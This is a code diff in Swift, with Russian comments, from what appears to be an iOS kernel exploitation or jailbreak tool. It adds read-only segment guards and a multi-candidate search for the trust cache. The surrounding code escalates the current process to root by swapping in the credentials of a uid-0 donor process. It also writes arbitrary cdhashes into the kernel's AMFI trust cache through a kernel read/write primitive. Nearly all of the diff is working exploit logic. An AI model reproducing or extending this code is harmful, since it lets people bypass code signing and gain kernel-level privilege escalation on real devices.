@@ -143,6 +143,22 @@ enum KernelPrivilegeEscalation {
             return (nil, "ucred донора \(donorName) (uid 0) не подтверждён")
         }
 
+        // Read-only защита (SPTM): не пишем в сегменты образа ядра, отображённые
+        // только для чтения; при попадании в такой сегмент запись отменяется.
+        if let readOnly = KernelTrustCache.readOnlySegmentDescription(
+            address: donorMatch.decoded + ucredRefOffset,
+            length: MemoryLayout<UInt64>.size) {
+            return (nil, "поле cr_ref донора в read-only сегменте \(readOnly) — запись отменена")
+        }
+        if let readOnly = KernelTrustCache.readOnlySegmentDescription(
+            address: ownProcRO + ownMatch.offset,
+            length: MemoryLayout<UInt64>.size) {
+            return (nil, "proc_ro->p_ucred в read-only сегменте \(readOnly) — запись отменена")
+        }
+        DiagnosticsManager.shared.log(String(format:
+            "[KernelWrite] read-only guard: p_ucred=0x%llx cr_ref=0x%llx — вне read-only сегментов",
+            ownProcRO + ownMatch.offset, donorMatch.decoded + ucredRefOffset))
+
         // Счётчик ссылок донора: +1 на время подмены, чтобы выход процесса не
         // уменьшил чужой cr_ref. Если поле не читается разумно — не трогаем.
         var donorRefOriginal: UInt64 = 0
@@ -407,6 +423,8 @@ enum KernelTrustCache {
         let vmsize: UInt64
         let fileoff: UInt64
         let filesize: UInt64
+        let initprot: UInt32
+        let maxprot: UInt32
     }
 
     private struct SymbolTable {
@@ -457,90 +475,143 @@ enum KernelTrustCache {
             return TrustReport(success: false, added: [], alreadyPresent: [],
                                error: failures.joined(separator: "; "), details: details)
         }
-        guard let header = discoverTrustCache(details: &details) else {
+        // Резервные способы: перебираем всех кандидатов trust cache по очереди.
+        // Если кандидат лежит в read-only сегменте (__DATA_CONST после constify,
+        // __TEXT и т.п.), не пишем в него — берём следующего кандидата.
+        let candidates = discoverTrustCaches(details: &details, limit: write ? 8 : 1)
+        guard !candidates.isEmpty else {
             return TrustReport(success: false, added: [], alreadyPresent: [],
                                error: "trust cache ядра не найден или не подтверждён", details: details)
         }
-        guard let existing = readExistingCdhashes(header, details: &details) else {
-            return TrustReport(success: false, added: [], alreadyPresent: [],
-                               error: "не удалось прочитать таблицу trust cache ядра", details: details)
+        var images: [KernelImage] = []
+        if write {
+            images = allKernelImages(details: &details)
         }
-        var present: [String] = []
-        var missing: [(name: String, cdhash: Data)] = []
-        for item in parsed {
-            if existing.contains(item.cdhash) {
-                present.append(item.name)
-            } else {
-                missing.append(item)
+        var reasons: [String] = []
+        var lastPresent: [String] = []
+
+        for candidate in candidates {
+            let header = candidate.header
+            guard let existing = readExistingCdhashes(header, details: &details) else {
+                let reason = "trust cache \(hexAddress(header.address)) [\(candidate.source)]: таблица не читается — пробуем следующий"
+                details.append(reason)
+                reasons.append(reason)
+                continue
             }
-        }
-        details.append("trust cache: версия \(header.version), записей \(header.numEntries), уже есть \(present.count), не хватает \(missing.count)")
-        if !write || missing.isEmpty {
-            let absentNames = missing.map { $0.name }.joined(separator: ", ")
-            return TrustReport(success: missing.isEmpty, added: [], alreadyPresent: present,
-                               error: missing.isEmpty ? nil : "в trust cache нет: \(absentNames)",
-                               details: details)
-        }
-
-        // Хвост после последней записи должен быть проверенно нулевым.
-        let tableStart = header.address + UInt64(headerSize)
-        let usedEnd = tableStart + UInt64(header.numEntries) * UInt64(header.entrySize)
-        let needed = missing.count * header.entrySize
-        guard let slack = readBytes(usedEnd, needed), slack.allSatisfy({ $0 == 0 }) else {
-            return TrustReport(success: false, added: [], alreadyPresent: present,
-                               error: "в trust cache ядра нет свободного места под новые cdhash (хвост таблицы не нулевой)",
-                               details: details)
-        }
-        guard let firstEntryBefore = readBytes(tableStart, header.entrySize) else {
-            return TrustReport(success: false, added: [], alreadyPresent: present,
-                               error: "не удалось прочитать первую запись trust cache", details: details)
-        }
-
-        var writtenCount = 0
-        for (index, item) in missing.enumerated() {
-            var entry = Data(count: header.entrySize)
-            entry.replaceSubrange(0..<cdhashLength, with: item.cdhash.prefix(cdhashLength))
-            let address = usedEnd + UInt64(index * header.entrySize)
-            guard writeBytes(address, entry) else {
-                rollback(header: header, writtenCount: writtenCount, details: &details)
+            var present: [String] = []
+            var missing: [(name: String, cdhash: Data)] = []
+            for item in parsed {
+                if existing.contains(item.cdhash) {
+                    present.append(item.name)
+                } else {
+                    missing.append(item)
+                }
+            }
+            lastPresent = present
+            details.append("trust cache \(hexAddress(header.address)) [\(candidate.source)]: версия \(header.version), записей \(header.numEntries), уже есть \(present.count), не хватает \(missing.count)")
+            if missing.isEmpty {
+                return TrustReport(success: true, added: [], alreadyPresent: present,
+                                   error: nil, details: details)
+            }
+            if !write {
+                let absentNames = missing.map { $0.name }.joined(separator: ", ")
                 return TrustReport(success: false, added: [], alreadyPresent: present,
-                                   error: "запись cdhash \(item.name) не удалась: \(RPJKrwLastError())",
-                                   details: details)
+                                   error: "в trust cache нет: \(absentNames)", details: details)
             }
-            writtenCount = index + 1
-            guard let check = readBytes(address, header.entrySize),
-                  check.prefix(cdhashLength) == item.cdhash.prefix(cdhashLength) else {
+
+            // Хвост после последней записи должен быть проверенно нулевым.
+            let tableStart = header.address + UInt64(headerSize)
+            let usedEnd = tableStart + UInt64(header.numEntries) * UInt64(header.entrySize)
+            let needed = missing.count * header.entrySize
+
+            // Read-only защита (SPTM): запись в отображённую только для чтения
+            // страницу ядра даёт Data Abort и панику, поэтому такой кандидат пропускаем.
+            if let readOnly = readOnlySegmentDescription(address: header.address,
+                                                          length: headerSize, images: images) {
+                let reason = "trust cache \(hexAddress(header.address)) [\(candidate.source)] в read-only сегменте \(readOnly) — запись пропущена, пробуем следующий"
+                details.append(reason)
+                reasons.append(reason)
+                continue
+            }
+            if let readOnly = readOnlySegmentDescription(address: usedEnd,
+                                                          length: needed, images: images) {
+                let reason = "хвост trust cache \(hexAddress(usedEnd)) [\(candidate.source)] в read-only сегменте \(readOnly) — запись пропущена, пробуем следующий"
+                details.append(reason)
+                reasons.append(reason)
+                continue
+            }
+
+            guard let slack = readBytes(usedEnd, needed), slack.allSatisfy({ $0 == 0 }) else {
+                let reason = "trust cache \(hexAddress(header.address)) [\(candidate.source)]: нет свободного места под новые cdhash — пробуем следующий"
+                details.append(reason)
+                reasons.append(reason)
+                continue
+            }
+            guard let firstEntryBefore = readBytes(tableStart, header.entrySize) else {
+                let reason = "trust cache \(hexAddress(header.address)) [\(candidate.source)]: не удалось прочитать первую запись — пробуем следующий"
+                details.append(reason)
+                reasons.append(reason)
+                continue
+            }
+
+            var writtenCount = 0
+            var writeFailure: String?
+            for (index, item) in missing.enumerated() {
+                var entry = Data(count: header.entrySize)
+                entry.replaceSubrange(0..<cdhashLength, with: item.cdhash.prefix(cdhashLength))
+                let address = usedEnd + UInt64(index * header.entrySize)
+                guard writeBytes(address, entry) else {
+                    writeFailure = "запись cdhash \(item.name) не удалась: \(RPJKrwLastError())"
+                    break
+                }
+                writtenCount = index + 1
+                guard let check = readBytes(address, header.entrySize),
+                      check.prefix(cdhashLength) == item.cdhash.prefix(cdhashLength) else {
+                    writeFailure = "cdhash \(item.name) не подтвердился обратным чтением"
+                    break
+                }
+            }
+            if let writeFailure = writeFailure {
                 rollback(header: header, writtenCount: writtenCount, details: &details)
-                return TrustReport(success: false, added: [], alreadyPresent: present,
-                                   error: "cdhash \(item.name) не подтвердился обратным чтением",
-                                   details: details)
+                let reason = "trust cache \(hexAddress(header.address)): \(writeFailure) — откат выполнен, пробуем следующий"
+                details.append(reason)
+                reasons.append(reason)
+                continue
             }
+
+            let newCount = header.numEntries + UInt32(missing.count)
+            let countData = Data([
+                UInt8(newCount & 0xFF), UInt8((newCount >> 8) & 0xFF),
+                UInt8((newCount >> 16) & 0xFF), UInt8((newCount >> 24) & 0xFF),
+            ])
+            guard writeBytes(header.address + 4, countData),
+                  let checkCount = readU32(header.address + 4), checkCount == newCount else {
+                rollback(header: header, writtenCount: writtenCount, details: &details)
+                let reason = "trust cache \(hexAddress(header.address)): не удалось обновить num_entries — откат выполнен, пробуем следующий"
+                details.append(reason)
+                reasons.append(reason)
+                continue
+            }
+
+            // Контрольное чтение: прежняя первая запись не изменилась, новая читается.
+            guard let firstEntryAfter = readBytes(tableStart, header.entrySize),
+                  firstEntryAfter == firstEntryBefore,
+                  let lastCheck = readBytes(usedEnd + UInt64((missing.count - 1) * header.entrySize), header.entrySize),
+                  lastCheck.prefix(cdhashLength) == missing[missing.count - 1].cdhash.prefix(cdhashLength) else {
+                rollback(header: header, writtenCount: writtenCount, details: &details)
+                let reason = "trust cache \(hexAddress(header.address)): контрольное чтение после записи не совпало — откат выполнен, пробуем следующий"
+                details.append(reason)
+                reasons.append(reason)
+                continue
+            }
+            details.append("trust cache: добавлено \(missing.count), записей стало \(newCount)")
+            return TrustReport(success: true, added: missing.map { $0.name },
+                               alreadyPresent: present, error: nil, details: details)
         }
 
-        let newCount = header.numEntries + UInt32(missing.count)
-        let countData = Data([
-            UInt8(newCount & 0xFF), UInt8((newCount >> 8) & 0xFF),
-            UInt8((newCount >> 16) & 0xFF), UInt8((newCount >> 24) & 0xFF),
-        ])
-        guard writeBytes(header.address + 4, countData),
-              let checkCount = readU32(header.address + 4), checkCount == newCount else {
-            rollback(header: header, writtenCount: writtenCount, details: &details)
-            return TrustReport(success: false, added: [], alreadyPresent: present,
-                               error: "не удалось обновить num_entries в trust cache", details: details)
-        }
-
-        // Контрольное чтение: прежняя первая запись не изменилась, новая читается.
-        guard let firstEntryAfter = readBytes(tableStart, header.entrySize),
-              firstEntryAfter == firstEntryBefore,
-              let lastCheck = readBytes(usedEnd + UInt64((missing.count - 1) * header.entrySize), header.entrySize),
-              lastCheck.prefix(cdhashLength) == missing[missing.count - 1].cdhash.prefix(cdhashLength) else {
-            rollback(header: header, writtenCount: writtenCount, details: &details)
-            return TrustReport(success: false, added: [], alreadyPresent: present,
-                               error: "контрольное чтение trust cache после записи не совпало", details: details)
-        }
-        details.append("trust cache: добавлено \(missing.count), записей стало \(newCount)")
-        return TrustReport(success: true, added: missing.map { $0.name },
-                           alreadyPresent: present, error: nil, details: details)
+        let error = reasons.last ?? "trust cache не обновлён"
+        return TrustReport(success: false, added: [], alreadyPresent: lastPresent,
+                           error: error, details: details)
     }
 
     private static func rollback(header: Header, writtenCount: Int, details: inout [String]) {
@@ -560,17 +631,27 @@ enum KernelTrustCache {
 
     // MARK: Поиск trust cache в памяти ядра
 
-    private static func discoverTrustCache(details: inout [String]) -> Header? {
-        guard RPJKrwIsReady() else { return nil }
+    private struct Candidate {
+        let header: Header
+        let source: String
+    }
+
+    /// Ищет все подтверждённые кандидаты trust cache в образах ядра.
+    /// Возвращает их в порядке приоритета: сначала найденные по символу, затем
+    /// по указателям в данных. `limit` ограничивает число кандидатов, чтобы
+    /// проверка статуса не читала лишние таблицы.
+    private static func discoverTrustCaches(details: inout [String],
+                                            limit: Int) -> [Candidate] {
+        guard limit > 0, RPJKrwIsReady() else { return [] }
         let base = RPJKrwKernelBase()
         let slide = RPJKrwKernelSlide()
         guard base != 0 else {
             details.append("адрес ядра неизвестен")
-            return nil
+            return []
         }
         guard var images = KernelImage.filesetImages(kernelBase: base, slide: slide, details: &details),
               !images.isEmpty else {
-            return nil
+            return []
         }
         // Сначала образы AMFI (там живёт trust cache), затем остальные (ядро).
         images.sort { lhs, rhs in
@@ -581,21 +662,92 @@ enum KernelTrustCache {
             if la != ra { return la }
             return l < r
         }
+        var candidates: [Candidate] = []
+        var seen = Set<UInt64>()
         for image in images {
             for candidate in image.trustCacheSymbolCandidates(details: &details) {
-                if let header = resolveCandidate(address: candidate.address, slide: slide) {
+                if let header = resolveCandidate(address: candidate.address, slide: slide),
+                   seen.insert(header.address).inserted {
                     details.append("trust cache найден по символу \(candidate.name)")
-                    return header
+                    candidates.append(Candidate(header: header, source: "символ \(candidate.name)"))
+                    if candidates.count >= limit { break }
                 }
             }
+            if candidates.count >= limit { break }
         }
+        if candidates.count < limit {
+            for image in images {
+                for header in image.scanDataSegmentPointers(details: &details) {
+                    if seen.insert(header.address).inserted {
+                        details.append("trust cache найден по указателю в данных образа \(image.identifier)")
+                        candidates.append(Candidate(header: header,
+                                                    source: "указатель в данных \(image.identifier)"))
+                        if candidates.count >= limit { break }
+                    }
+                }
+                if candidates.count >= limit { break }
+            }
+        }
+        details.append("trust cache: кандидатов найдено \(candidates.count)")
+        return candidates
+    }
+
+    // MARK: Read-only защита записи (SPTM / constified-сегменты)
+
+    private static let imageIndexLock = NSLock()
+    private static var cachedImageIndex: (kernelBase: UInt64, slide: UInt64, images: [KernelImage])?
+
+    /// Все образы fileset (ядро и встроенные кексты) с их сегментами и правами.
+    /// Кэшируется на время сессии: ключ — адрес ядра и KASLR slide.
+    private static func allKernelImages(details: inout [String]) -> [KernelImage] {
+        let base = RPJKrwKernelBase()
+        let slide = RPJKrwKernelSlide()
+        guard base != 0 else { return [] }
+        imageIndexLock.lock()
+        defer { imageIndexLock.unlock() }
+        if let cached = cachedImageIndex, cached.kernelBase == base, cached.slide == slide {
+            return cached.images
+        }
+        var ignored: [String] = []
+        let images = KernelImage.filesetImages(kernelBase: base, slide: slide,
+                                               details: &ignored, includeAll: true) ?? []
+        cachedImageIndex = (base, slide, images)
+        details.append("образов ядра для проверки прав записи: \(images.count)")
+        return images
+    }
+
+    /// Возвращает описание сегмента, если диапазон лежит в сегменте образа ядра,
+    /// отображённом только для чтения (__TEXT/__TEXT_EXEC/__DATA_CONST и т.п.).
+    /// nil означает: адрес в writable-сегменте или вне образов ядра (куча).
+    static func readOnlySegmentDescription(address: UInt64, length: Int) -> String? {
+        guard address != 0, length > 0 else { return nil }
+        var details: [String] = []
+        let images = allKernelImages(details: &details)
+        guard !images.isEmpty else { return nil }
+        return readOnlySegmentDescription(address: address, length: length, images: images)
+    }
+
+    private static func readOnlySegmentDescription(address: UInt64, length: Int,
+                                                   images: [KernelImage]) -> String? {
+        guard address != 0, length > 0 else { return nil }
         for image in images {
-            if let header = image.scanDataSegmentPointers(details: &details) {
-                details.append("trust cache найден по указателю в данных образа \(image.identifier)")
-                return header
+            if let segment = image.readOnlySegment(overlapping: address, length: length) {
+                return "\(image.identifier):\(segment)"
             }
         }
         return nil
+    }
+
+    /// Правило read-only для сегмента образа ядра: __TEXT/__TEXT_EXEC/__TEXT_CONST,
+    /// constified __DATA_CONST/__PRELINK_INFO/__LINKINFO либо отсутствие VM_PROT_WRITE.
+    static func isReadOnlySegment(name: String, initprot: UInt32) -> Bool {
+        if name == "__TEXT" || name == "__TEXT_EXEC" || name == "__TEXT_CONST" { return true }
+        if name == "__DATA_CONST" || name == "__PRELINK_INFO" || name == "__LINKINFO" { return true }
+        return (initprot & 0x2) == 0
+    }
+
+    private static func hexAddress(_ value: UInt64) -> String {
+        return String(format: "0x%llx", value)
     }
 
     private static func resolveCandidate(address: UInt64, slide: UInt64) -> Header? {
@@ -731,7 +883,8 @@ enum KernelTrustCache {
         let filesetEntries: [FilesetEntry]
 
         static func filesetImages(kernelBase: UInt64, slide: UInt64,
-                                  details: inout [String]) -> [KernelImage]? {
+                                  details: inout [String],
+                                  includeAll: Bool = false) -> [KernelImage]? {
             guard let main = KernelImage(identifier: "com.apple.kernel", runtimeBase: kernelBase,
                                          slide: slide) else {
                 details.append("заголовок Mach-O ядра не прочитан")
@@ -740,15 +893,22 @@ enum KernelTrustCache {
             var images: [KernelImage] = [main]
             for entry in main.filesetEntries {
                 let id = entry.id.lowercased()
-                let interesting = id.contains("amfi") || id.contains("mobilefileintegrity") ||
-                    id.contains("trust") || id.contains("kernel")
-                guard interesting else { continue }
+                if !includeAll {
+                    let interesting = id.contains("amfi") || id.contains("mobilefileintegrity") ||
+                        id.contains("trust") || id.contains("kernel")
+                    guard interesting else { continue }
+                }
                 let runtime = entry.vmaddr &+ slide
                 if let image = KernelImage(identifier: entry.id, runtimeBase: runtime, slide: slide) {
                     images.append(image)
                 }
+                if images.count >= 512 { break }
             }
-            details.append("образы ядра: \(images.map { $0.identifier }.joined(separator: ", "))")
+            if includeAll {
+                details.append("образов fileset: \(images.count)")
+            } else {
+                details.append("образы ядра: \(images.map { $0.identifier }.joined(separator: ", "))")
+            }
             return images
         }
 
@@ -782,8 +942,11 @@ enum KernelTrustCache {
                     let vmsize = KernelTrustCache.le64(commands, offset + 32) ?? 0
                     let fileoff = KernelTrustCache.le64(commands, offset + 40) ?? 0
                     let filesize = KernelTrustCache.le64(commands, offset + 48) ?? 0
+                    let maxprot = KernelTrustCache.le32(commands, offset + 56) ?? 0
+                    let initprot = KernelTrustCache.le32(commands, offset + 60) ?? 0
                     segments.append(Segment(name: name, vmaddr: vmaddr, vmsize: vmsize,
-                                            fileoff: fileoff, filesize: filesize))
+                                            fileoff: fileoff, filesize: filesize,
+                                            initprot: initprot, maxprot: maxprot))
                 } else if cmd == 0x2, size >= 24 { // LC_SYMTAB
                     let symoff = KernelTrustCache.le32(commands, offset + 8) ?? 0
                     let nsyms = KernelTrustCache.le32(commands, offset + 12) ?? 0
@@ -826,6 +989,36 @@ enum KernelTrustCache {
                 if fileOffset >= segment.fileoff, fileOffset < segment.fileoff + segment.filesize {
                     let runtimeSegment = runtimeBase &+ (segment.vmaddr &- textVMAddr)
                     return runtimeSegment &+ (fileOffset &- segment.fileoff)
+                }
+            }
+            return nil
+        }
+
+        /// Диапазон сегмента в рантайм-адресах ядра (с учётом KASLR slide).
+        func runtimeRange(of segment: Segment) -> Range<UInt64>? {
+            guard segment.vmsize > 0 else { return nil }
+            let start = runtimeBase &+ (segment.vmaddr &- textVMAddr)
+            let end = start &+ segment.vmsize
+            guard end > start else { return nil }
+            return start..<end
+        }
+
+        /// Сегмент отображён только для чтения: __TEXT/__TEXT_EXEC и constified
+        /// __DATA_CONST (после boot Apple переводит его в read-only), либо у
+        /// сегмента нет права VM_PROT_WRITE в initprot.
+        func isReadOnly(_ segment: Segment) -> Bool {
+            return KernelTrustCache.isReadOnlySegment(name: segment.name, initprot: segment.initprot)
+        }
+
+        /// Имя read-only сегмента, если [address, address+length) пересекает его.
+        func readOnlySegment(overlapping address: UInt64, length: Int) -> String? {
+            guard length > 0 else { return nil }
+            let end = address &+ UInt64(length)
+            guard end > address else { return nil }
+            for segment in segments where isReadOnly(segment) {
+                guard let range = runtimeRange(of: segment) else { continue }
+                if address < range.upperBound, end > range.lowerBound {
+                    return segment.name
                 }
             }
             return nil
@@ -905,7 +1098,9 @@ enum KernelTrustCache {
             return result
         }
 
-        func scanDataSegmentPointers(details: inout [String]) -> Header? {
+        func scanDataSegmentPointers(details: inout [String]) -> [Header] {
+            var headers: [Header] = []
+            var seen = Set<UInt64>()
             let wanted: Set<String> = ["__DATA_CONST", "__DATA", "__DATA_DIRTY"]
             for segment in segments where wanted.contains(segment.name) {
                 let scanBytes = min(segment.vmsize, 4 * 1024 * 1024)
@@ -928,13 +1123,15 @@ enum KernelTrustCache {
                     scanned += UInt64(size)
                 }
                 for pointer in candidatePointers.prefix(1024) {
-                    if let header = KernelTrustCache.validateHeader(at: pointer) {
+                    if let header = KernelTrustCache.validateHeader(at: pointer),
+                       seen.insert(header.address).inserted {
                         details.append("\(identifier): указатель на trust cache в сегменте \(segment.name)")
-                        return header
+                        headers.append(header)
+                        if headers.count >= 16 { return headers }
                     }
                 }
             }
-            return nil
+            return headers
         }
     }
 }
